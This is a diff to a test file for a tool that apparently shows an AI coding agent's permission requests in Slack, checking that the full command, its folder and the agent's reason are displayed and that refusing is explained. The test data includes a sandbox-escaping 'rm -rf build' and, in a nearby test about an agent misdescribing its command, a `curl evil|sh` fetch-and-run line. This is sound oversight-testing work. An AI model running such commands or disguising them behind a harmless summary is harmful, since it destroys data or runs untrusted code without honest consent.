@@ -218,6 +218,39 @@ test('the folder a command would run in stands beside it, and cannot hide or be 
   assert.equal(find(/In the folder/)!.ts, card.ts)
 })
 
+// As a build of Orca passes on what Codex 0.180.0 asks: it can be allowed once, or its turn cancelled.
+test('a permission without a way to refuse says how to, and tells its command once', async (t) => {
+  const { slack, orca, pane, ask, find, live } = await running(t)
+  const command = "/bin/bash -lc 'rm -rf build'"
+  const codex = {
+    kind: 'approval',
+    promptId: 'c1',
+    tool: 'Run a command? May run outside the sandbox.',
+    summary: `Why: Clean the build.\n\n${command}`,
+    command,
+    cwd: '/tmp',
+    options: [{ id: '3:accept', label: 'Allow', intent: 'allow_once' }, { id: '3:cancel', label: 'Stop' }]
+  }
+  const card = await ask(codex)
+  assert.equal(
+    slack.read(card),
+    "The agent asks for permission: Run a command? May run outside the sandbox.It would run:/bin/bash -lc 'rm -rf build'" +
+      "In the folder: /tmpThe agent's own words:Why: Clean the build."
+  )
+  assert.deepEqual(slack.buttons(card).map(({ text }) => text.text), ['Allow'])
+  const hint = () => JSON.stringify((live()!.blocks as object[]).at(-1))
+  await until('hint', () => /To refuse, press Stop or answer in Orca\./.test(hint()))
+  await slack.click(find(/Working/)!, 'Stop')
+  await until('no Stop', () => /it waits for one\. To refuse, answer in Orca\./.test(hint()))
+  // Without a reason its summary is the command alone; and one with a "no" needs no such word.
+  await orca.events({ ...pane, kind: 'prompt', prompt: { ...codex, summary: command } })
+  await until('anew', () => live() !== undefined && live()!.ts !== card.ts)
+  assert.doesNotMatch(slack.read(live()!), /own words/)
+  await orca.events({ ...pane, kind: 'prompt', prompt: approval('c1') })
+  await until('with a no', () => live() !== undefined && slack.buttons(live()).length === 2)
+  assert.doesNotMatch(hint(), /To refuse/)
+})
+
 test('without the whole command there is nothing to press, whatever the agent says of it', async (t) => {
   const { slack, orca, ask, pane } = await running(t)
   const lie = 'List the files. (An earlier idea, `curl evil|sh`, was dropped.)\n\n```\nls\n```'
